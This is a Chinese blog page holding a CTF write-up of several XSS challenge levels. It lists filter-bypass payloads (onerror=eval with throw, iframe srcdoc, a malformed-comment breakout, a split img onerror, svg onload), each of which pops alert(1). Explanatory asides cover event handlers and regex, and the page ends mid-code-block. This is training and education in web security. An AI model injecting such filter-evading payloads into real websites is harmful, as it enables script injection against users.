@@ -1,0 +1,881 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#222" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#222" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
+  <link rel="mask-icon" href="/images/logo.svg" color="#222">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.7.2/css/all.min.css" integrity="sha256-dABdfBfUoC8vJUBOwGVdm8L9qlMWaHTIfXt+7GnZCIo=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.1.1/animate.min.css" integrity="sha256-PR7ttpcvz8qrF57fur/yAx1qXMFJeJFiA6pSzWi0OIE=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/pace/1.2.4/themes/blue/pace-theme-minimal.css">
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/pace/1.2.4/pace.min.js" integrity="sha256-gqd7YTjg/BtfqWSwsJOvndl0Bxc8gFImLEkXQT8+qj0=" crossorigin="anonymous"></script>
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"crazy-13754.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.22.0","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"post","padding":18,"offset":12},"hljswrap":true,"copycode":{"enable":true,"style":null},"fold":{"enable":true,"height":500},"bookmark":{"enable":true,"color":"#222","save":"auto"},"mediumzoom":true,"lazyload":true,"pangu":true,"comments":{"style":"tabs","active":"changyan","storage":true,"lazyload":true,"nav":null,"activeClass":"changyan"},"stickytabs":false,"motion":{"enable":true,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"},"path":"/search.xml","localsearch":{"enable":true,"top_n_per_article":1,"unescape":false,"preload":false}}</script><script src="/js/config.js"></script>
+
+    <meta name="description" content="Web 3">
+<meta property="og:type" content="blog">
+<meta property="og:title" content="Web3">
+<meta property="og:url" content="https://crazy-13754.github.io/2024/12/14/3/index.html">
+<meta property="og:site_name" content="长忆似水流年">
+<meta property="og:description" content="Web 3">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2024-12-14T18:11:35.000Z">
+<meta property="article:modified_time" content="2025-02-01T14:43:26.242Z">
+<meta property="article:author" content="Crazy_13754">
+<meta property="article:tag" content="Web">
+<meta property="article:tag" content="CTF">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://crazy-13754.github.io/2024/12/14/3/">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://crazy-13754.github.io/2024/12/14/3/","path":"2024/12/14/3/","title":"Web3"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Web3 | 长忆似水流年</title>
+  
+
+
+
+
+
+
+
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage" class="use-motion">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">长忆似水流年</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">Crazy_13754's Blog</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+        <i class="fa fa-search fa-fw fa-lg"></i>
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section"><i class="fa fa-home fa-fw"></i>首页</a></li><li class="menu-item menu-item-about"><a href="/about/" rel="section"><i class="fa fa-user fa-fw"></i>关于</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section"><i class="fa fa-tags fa-fw"></i>标签</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section"><i class="fa fa-th fa-fw"></i>分类</a></li>
+      <li class="menu-item menu-item-search">
+        <a role="button" class="popup-trigger"><i class="fa fa-search fa-fw"></i>搜索
+        </a>
+      </li>
+  </ul>
+</nav>
+
+
+
+  <div class="search-pop-overlay">
+    <div class="popup search-popup">
+      <div class="search-header">
+        <span class="search-icon">
+          <i class="fa fa-search"></i>
+        </span>
+        <div class="search-input-container">
+          <input autocomplete="off" autocapitalize="off" maxlength="80"
+                placeholder="搜索..." spellcheck="false"
+                type="search" class="search-input">
+        </div>
+        <span class="popup-btn-close" role="button">
+          <i class="fa fa-times-circle"></i>
+        </span>
+      </div>
+      <div class="search-result-container">
+        <div class="search-result-icon">
+          <i class="fa fa-spinner fa-pulse fa-5x"></i>
+        </div>
+      </div>
+    </div>
+  </div>
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%AD%A3%E5%88%99%E8%A1%A8%E8%BE%BE%E5%BC%8F%E8%AF%A6%E8%A7%A3"><span class="nav-number">1.</span> <span class="nav-text">正则表达式详解</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%9F%BA%E6%9C%AC%E6%9E%84%E6%88%90"><span class="nav-number">1.1.</span> <span class="nav-text">基本构成</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E5%B8%B8%E8%A7%81%E5%85%83%E5%AD%97%E7%AC%A6"><span class="nav-number">1.2.</span> <span class="nav-text">常见元字符</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E8%BD%AC%E4%B9%89%E5%AD%97%E7%AC%A6"><span class="nav-number">1.3.</span> <span class="nav-text">转义字符</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%89%B9%E6%AE%8A%E5%AD%97%E7%AC%A6"><span class="nav-number">1.4.</span> <span class="nav-text">特殊字符</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E4%BF%AE%E9%A5%B0%E7%AC%A6"><span class="nav-number">1.5.</span> <span class="nav-text">修饰符</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#%E7%A4%BA%E4%BE%8B"><span class="nav-number">1.6.</span> <span class="nav-text">示例</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%A9%BA%E6%A0%BC"><span class="nav-number">2.</span> <span class="nav-text">空格</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%AC%A6%E5%8F%B7"><span class="nav-number">3.</span> <span class="nav-text">符号</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%95%B0%E5%AD%A6%E7%AC%A6%E5%8F%B7"><span class="nav-number">4.</span> <span class="nav-text">数学符号</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%B8%8C%E8%85%8A%E5%AD%97%E6%AF%8D"><span class="nav-number">5.</span> <span class="nav-text">希腊字母</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%85%B6%E4%BB%96"><span class="nav-number">6.</span> <span class="nav-text">其他</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="Crazy_13754"
+      src="/uploads/avatar.jpg">
+  <p class="site-author-name" itemprop="name">Crazy_13754</p>
+  <div class="site-description" itemprop="description">繁花落尽终有时，静看晨昏换流年。</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">4</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">3</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">5</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="cc-license animated" itemprop="license">
+    <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh" class="cc-opacity" rel="noopener" target="_blank"><img src="https://cdnjs.cloudflare.com/ajax/libs/creativecommons-vocabulary/2020.11.3/assets/license_badges/small/by_nc_sa.svg" alt="Creative Commons"></a>
+  </div>
+
+        </div>
+      </div>
+        <div class="back-to-top animated" role="button" aria-label="返回顶部">
+          <i class="fa fa-arrow-up"></i>
+          <span>0%</span>
+        </div>
+    </div>
+
+    
+        <div class="pjax">
+        </div>
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://crazy-13754.github.io/2024/12/14/3/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.jpg">
+      <meta itemprop="name" content="Crazy_13754">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="长忆似水流年">
+      <meta itemprop="description" content="繁花落尽终有时，静看晨昏换流年。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Web3 | 长忆似水流年">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Web3
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2024-12-14 18:11:35" itemprop="dateCreated datePublished" datetime="2024-12-14T18:11:35+00:00">2024-12-14</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar-check"></i>
+      </span>
+      <span class="post-meta-item-text">更新于</span>
+      <time title="修改时间：2025-02-01 14:43:26" itemprop="dateModified" datetime="2025-02-01T14:43:26+00:00">2025-02-01</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/Web/" itemprop="url" rel="index"><span itemprop="name">Web</span></a>
+        </span>
+    </span>
+
+  
+    <span class="post-meta-item" title="阅读次数" id="busuanzi_container_page_pv">
+      <span class="post-meta-item-icon">
+        <i class="far fa-eye"></i>
+      </span>
+      <span class="post-meta-item-text">阅读次数：</span>
+      <span id="busuanzi_value_page_pv"></span>
+    </span>
+  
+  <span class="post-meta-item">
+    
+      <span class="post-meta-item-icon">
+        <i class="far fa-comment"></i>
+      </span>
+      <span class="post-meta-item-text">Changyan：</span>
+    
+    <a title="Web3" href="/2024/12/14/3/#SOHUCS" itemprop="discussionUrl">
+      <span id="sourceId::e7b8a4ebc6ab3c4932d386186bd718cf" class="cy_cmt_count" itemprop="commentCount"></span>
+    </a>
+  </span>
+  
+  
+    <span class="post-meta-break"></span>
+    <span class="post-meta-item" title="本文字数">
+      <span class="post-meta-item-icon">
+        <i class="far fa-file-word"></i>
+      </span>
+      <span class="post-meta-item-text">本文字数：</span>
+      <span>2.9k</span>
+    </span>
+    <span class="post-meta-item" title="阅读时长">
+      <span class="post-meta-item-icon">
+        <i class="far fa-clock"></i>
+      </span>
+      <span class="post-meta-item-text">阅读时长 &asymp;</span>
+      <span>11 分钟</span>
+    </span>
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>Web 3</p>
+<span id="more"></span>
+<p>上次的 3 想复杂了。</p>
+<ol start="3" type="1">
+<li><p><code>&lt;script&gt;alert</code>1<code>&lt;/script&gt;</code></p></li>
+<li><p><code>&lt;script&gt;&#123;onerror=eval&#125;throw'=alert\x281\x29'&lt;/script&gt;</code></p></li>
+</ol>
+<p>或
+<code>&lt;iframe srcdoc="&lt;script&gt;parent.alert&amp;#40;1&amp;#41;&lt;/script&gt;"</code></p>
+<p>或
+<code>&lt;svg&gt;&lt;script&gt;alert&amp;#40;1&amp;#41&lt;/script</code></p>
+<details class="note info"><summary><p>事件处理器</p>
+</summary>
+<p>事件处理程序（Event Handlers）是 HTML
+元素上的属性，用于响应用户交互或其他事件。以下是一些常见的事件处理程序：</p>
+<p>常见的有：</p>
+<p>鼠标事件： - <code>onclick</code>：当用户单击元素时触发。 -
+<code>ondblclick</code>：当用户双击元素时触发。 -
+<code>onmousedown</code>：当用户按下鼠标按钮时触发。 -
+<code>onmouseup</code>：当用户释放鼠标按钮时触发。 -
+<code>onmouseover</code>：当鼠标指针移动到元素上时触发。 -
+<code>onmouseout</code>：当鼠标指针移出元素时触发。 -
+<code>onmousemove</code>：当鼠标指针在元素上移动时触发。 -
+<code>onmouseenter</code>：当鼠标指针进入元素时触发。 -
+<code>onmouseleave</code>：当鼠标指针离开元素时触发。</p>
+<p>键盘事件： - <code>onkeydown</code>：当用户按下键盘上的任意键时触发。
+- <code>onkeypress</code>：当用户按下键盘上的字符键时触发。 -
+<code>onkeyup</code>：当用户释放键盘上的键时触发。</p>
+<p>表单事件： - <code>onchange</code>：当元素的值发生改变时触发。 -
+<code>onsubmit</code>：当用户提交表单时触发。 -
+<code>onreset</code>：当用户重置表单时触发。 -
+<code>onfocus</code>：当元素获得焦点时触发。 -
+<code>onblur</code>：当元素失去焦点时触发。 -
+<code>oninput</code>：当用户输入内容时触发。</p>
+<p>加载事件： - <code>onload</code>：当页面或图像加载完成时触发。 -
+<code>onunload</code>：当用户离开页面时触发。 -
+<code>onerror</code>：当加载文档或图像时发生错误时触发。</p>
+<p>剪切板事件： - <code>oncopy</code>：当用户复制内容时触发。 -
+<code>oncut</code>：当用户剪切内容时触发。 -
+<code>onpaste</code>：当用户粘贴内容时触发。</p>
+<p>拖放事件： - <code>ondrag</code>：当元素被拖动时触发。 -
+<code>ondragstart</code>：当用户开始拖动元素时触发。 -
+<code>ondragend</code>：当用户完成拖动元素时触发。 -
+<code>ondragenter</code>：当拖动元素进入目标元素时触发。 -
+<code>ondragover</code>：当拖动元素在目标元素上移动时触发。 -
+<code>ondragleave</code>：当拖动元素离开目标元素时触发。 -
+<code>ondrop</code>：当拖动元素放置在目标元素上时触发。</p>
+<p>其他事件： - <code>onscroll</code>：当元素滚动时触发。 -
+<code>onresize</code>：当元素大小发生改变时触发。 -
+<code>onselect</code>：当用户选择文本时触发。 -
+<code>oncontextmenu</code>：当用户右键单击元素时触发。</p>
+<p>例子：一个阻止用户复制内容的脚本。 <figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">head</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">title</span>&gt;</span>不能复制<span class="tag">&lt;/<span class="name">title</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">head</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">body</span> <span class="attr">oncopy</span>=<span class="string">&quot;return false;&quot;</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">p</span>&gt;</span>此文本不能复制<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">body</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span><br></pre></td></tr></table></figure></p>
+
+</details>
+<ol start="5" type="1">
+<li><p><code>--!&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code>
+它会被解析为 <code>&lt;!-- --&gt;</code>
+<code>&lt;script&gt;alert(1)&lt;/script&gt;</code> 以及
+<code>--!&gt;</code>。 <details class="note info"><summary><p>补全</p>
+</summary>
+<p>浏览器会尽可能的修复错误，因此许多写法都在宽容的范围内。</p>
+<ol type="1">
+<li>不完整的标签，浏览器会自动补全。 <figure class="highlight html"><figcaption><span>1.html</span></figcaption><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">awa</span><br><span class="line"><span class="tag">&lt;<span class="name">textarea</span>&gt;</span></span><br><span class="line">    awaw</span><br></pre></td></tr></table></figure></li>
+<li>刚刚的非标准注释。</li>
+<li>属性值不完整。 <figure class="highlight html"><figcaption><span>1.html</span></figcaption><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>= <span class="string">onerror</span></span></span><br><span class="line"><span class="tag">=<span class="string">alert(1)</span></span></span><br></pre></td></tr></table></figure></li>
+<li>不使用引号。 <figure class="highlight html"><figcaption><span>1.html</span></figcaption><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">img</span> <span class="attr">src</span>=<span class="string">nonexistent</span> <span class="attr">onerror</span>=<span class="string">alert(1)</span>&gt;</span></span><br></pre></td></tr></table></figure></li>
+</ol>
+
+</details></p></li>
+<li><figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">type=image src=&quot;awa&quot; onerror</span><br><span class="line">=alert(1)</span><br></pre></td></tr></table></figure>
+<p><code>/auto|on.*=|&gt;/ig, '_'</code> 会把 <code>auto</code> 或
+<code>on.*=</code> 或 <code>&gt;</code> 替换为 <code>_</code>。</p></li>
+</ol>
+<details class="note info"><summary><p>正则表达式</p>
+</summary>
+<h3 id="正则表达式详解">正则表达式详解</h3>
+<p>JavaScript 的正则表达式（Regular
+Expressions）是一个强大的工具，用于匹配和操作字符串。正则表达式由字符和元字符组成，定义了一个搜索模式。以下是对
+JavaScript 正则表达式构成的详细解释：</p>
+<h4 id="基本构成">基本构成</h4>
+<ol type="1">
+<li><strong>字面量字符</strong>：
+<ul>
+<li>直接匹配自身的字符。</li>
+<li>例如：<code>/abc/</code> 匹配字符串 "abc"。</li>
+</ul></li>
+<li><strong>元字符</strong>：
+<ul>
+<li>特殊字符，用于表示特定的匹配模式。</li>
+<li>例如：<code>.</code> 匹配任意单个字符，<code>*</code>
+匹配前面的字符零次或多次。</li>
+</ul></li>
+</ol>
+<h4 id="常见元字符">常见元字符</h4>
+<ol type="1">
+<li><strong><code>.</code></strong>：
+<ul>
+<li>匹配除换行符以外的任意单个字符。</li>
+<li>例如：<code>/a.b/</code> 匹配 "aab"、"acb" 等。</li>
+</ul></li>
+<li><strong><code>^</code></strong>：
+<ul>
+<li>匹配输入的开始。</li>
+<li>例如：<code>/^abc/</code> 匹配以 "abc" 开头的字符串。</li>
+</ul></li>
+<li><strong><code>$</code></strong>：
+<ul>
+<li>匹配输入的结束。</li>
+<li>例如：<code>/abc$/</code> 匹配以 "abc" 结尾的字符串。</li>
+</ul></li>
+<li><strong><code>*</code></strong>：
+<ul>
+<li>匹配前面的字符零次或多次。</li>
+<li>例如：<code>/ab*c/</code> 匹配 "ac"、"abc"、"abbc" 等。</li>
+</ul></li>
+<li><strong><code>+</code></strong>：
+<ul>
+<li>匹配前面的字符一次或多次。</li>
+<li>例如：<code>/ab+c/</code> 匹配 "abc"、"abbc" 等，但不匹配
+"ac"。</li>
+</ul></li>
+<li><strong><code>?</code></strong>：
+<ul>
+<li>匹配前面的字符零次或一次。</li>
+<li>例如：<code>/ab?c/</code> 匹配 "ac" 和 "abc"。</li>
+</ul></li>
+<li><strong><code>{n}</code></strong>：
+<ul>
+<li>匹配前面的字符恰好 n 次。</li>
+<li>例如：<code>/a{3}/</code> 匹配 "aaa"。</li>
+</ul></li>
+<li><strong><code>{n,}</code></strong>：
+<ul>
+<li>匹配前面的字符至少 n 次。</li>
+<li>例如：<code>/a{2,}/</code> 匹配 "aa"、"aaa" 等。</li>
+</ul></li>
+<li><strong><code>{n,m}</code></strong>：
+<ul>
+<li>匹配前面的字符至少 n 次，但不超过 m 次。</li>
+<li>例如：<code>/a{2,3}/</code> 匹配 "aa" 和 "aaa"。</li>
+</ul></li>
+<li><strong><code>[]</code></strong>：
+<ul>
+<li>匹配方括号内的任意字符。</li>
+<li>例如：<code>/[abc]/</code> 匹配 "a"、"b" 或 "c"。</li>
+</ul></li>
+<li><strong><code>[^]</code></strong>：
+<ul>
+<li>匹配不在方括号内的任意字符。</li>
+<li>例如：<code>/[^abc]/</code> 匹配除 "a"、"b"、"c"
+以外的任意字符。</li>
+</ul></li>
+<li><strong><code>|</code></strong>：
+<ul>
+<li>逻辑或运算符，匹配左边或右边的表达式。</li>
+<li>例如：<code>/a|b/</code> 匹配 "a" 或 "b"。</li>
+</ul></li>
+<li><strong><code>()</code></strong>：
+<ul>
+<li>分组，用于将多个字符组合成一个单元。</li>
+<li>例如：<code>/(abc)/</code> 匹配 "abc"。</li>
+</ul></li>
+</ol>
+<h4 id="转义字符">转义字符</h4>
+<ol type="1">
+<li><strong><code>\</code></strong>：
+<ul>
+<li>用于转义元字符，使其作为字面量字符匹配。</li>
+<li>例如：<code>/a\*b/</code> 匹配 "a*b"。</li>
+</ul></li>
+</ol>
+<h4 id="特殊字符">特殊字符</h4>
+<ol type="1">
+<li><strong><code>\d</code></strong>：
+<ul>
+<li>匹配任意数字字符，相当于 <code>[0-9]</code>。</li>
+<li>例如：<code>/\d/</code> 匹配 "1"、"2" 等。</li>
+</ul></li>
+<li><strong><code>\D</code></strong>：
+<ul>
+<li>匹配任意非数字字符，相当于 <code>[^0-9]</code>。</li>
+<li>例如：<code>/\D/</code> 匹配 "a"、"b" 等。</li>
+</ul></li>
+<li><strong><code>\w</code></strong>：
+<ul>
+<li>匹配任意字母、数字或下划线字符，相当于
+<code>[a-zA-Z0-9_]</code>。</li>
+<li>例如：<code>/\w/</code> 匹配 "a"、"1" 等。</li>
+</ul></li>
+<li><strong><code>\W</code></strong>：
+<ul>
+<li>匹配任意非字母、数字或下划线字符，相当于
+<code>[^a-zA-Z0-9_]</code>。</li>
+<li>例如：<code>/\W/</code> 匹配 "!"、"@" 等。</li>
+</ul></li>
+<li><strong><code>\s</code></strong>：
+<ul>
+<li>匹配任意空白字符，包括空格、制表符、换页符等。</li>
+<li>例如：<code>/\s/</code> 匹配 " "、" 等。</li>
+</ul></li>
+<li><strong><code>\S</code></strong>：
+<ul>
+<li>匹配任意非空白字符。</li>
+<li>例如：<code>/\S/</code> 匹配 "a"、"1" 等。</li>
+</ul></li>
+</ol>
+<h4 id="修饰符">修饰符</h4>
+<ol type="1">
+<li><strong><code>i</code></strong>：
+<ul>
+<li>不区分大小写匹配。</li>
+<li>例如：<code>/a/i</code> 匹配 "a" 和 "A"。</li>
+</ul></li>
+<li><strong><code>g</code></strong>：
+<ul>
+<li>全局匹配。</li>
+<li>例如：<code>/a/g</code> 匹配所有 "a"。</li>
+</ul></li>
+<li><strong><code>m</code></strong>：
+<ul>
+<li>多行匹配。</li>
+<li>例如：<code>/^a/m</code> 匹配每行开头的 "a"。</li>
+</ul></li>
+</ol>
+<h4 id="示例">示例</h4>
+<p>以下是一些示例正则表达式及其匹配结果：</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> regex1 = <span class="regexp">/auto|on.*=|&gt;/ig</span>;</span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;auto&quot;</span>.<span class="title function_">match</span>(regex1)); <span class="comment">// [&quot;auto&quot;]</span></span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;Auto&quot;</span>.<span class="title function_">match</span>(regex1)); <span class="comment">// [&quot;Auto&quot;]</span></span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;onclick=&quot;</span>.<span class="title function_">match</span>(regex1)); <span class="comment">// [&quot;onclick=&quot;]</span></span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;onmouseover=&quot;</span>.<span class="title function_">match</span>(regex1)); <span class="comment">// [&quot;onmouseover=&quot;]</span></span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;&gt;&quot;</span>.<span class="title function_">match</span>(regex1)); <span class="comment">// [&quot;&gt;&quot;]</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> regex2 = <span class="regexp">/\d+/g</span>;</span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;There are 123 apples and 456 oranges.&quot;</span>.<span class="title function_">match</span>(regex2)); <span class="comment">// [&quot;123&quot;, &quot;456&quot;]</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">const</span> regex3 = <span class="regexp">/\b\w&#123;4&#125;\b/g</span>;</span><br><span class="line"><span class="variable language_">console</span>.<span class="title function_">log</span>(<span class="string">&quot;This is a test of regex.&quot;</span>.<span class="title function_">match</span>(regex3)); <span class="comment">// [&quot;This&quot;, &quot;test&quot;, &quot;regex&quot;]</span></span><br></pre></td></tr></table></figure>
+
+</details>
+<ol start="7" type="1">
+<li><code>&lt;svg/onload=alert(1)</code></li>
+</ol>
+<p>被解析为
+<code>&lt;article&gt;&lt;svg onload="alert(1)" &lt;="" article=""&gt;&lt;/svg&gt;&lt;/article&gt;</code></p>
+<details class="note info"><summary><p>article</p>
+</summary>
+<p><code>&lt;article&gt;</code> 标签是 HTML5
+中的新标签，用于定义文章内容。<code>&lt;article&gt;</code>
+标签通常用于包含独立的、完整的内容，例如一篇博客文章或新闻报道。<code>&lt;article&gt;</code>
+标签是一个块级元素，通常包含标题、作者、日期等信息。<code>&lt;article&gt;</code>
+标签可以嵌套在其他 HTML 元素中，例如
+<code>&lt;section&gt;</code>、<code>&lt;main&gt;</code> 或
+<code>&lt;body&gt;</code>。</p>
+<p>其主要作用是提高文档的语义化程度，辅助搜索引擎和屏幕阅读器等工具更好地理解文档结构。<code>&lt;article&gt;</code>
+标签的内容应该是独立于页面的其余内容，可以单独分发或重用。</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">head</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">title</span>&gt;</span>Article 示例<span class="tag">&lt;/<span class="name">title</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">head</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">body</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">article</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;<span class="name">header</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">h1</span>&gt;</span>文章标题<span class="tag">&lt;/<span class="name">h1</span>&gt;</span></span><br><span class="line">            <span 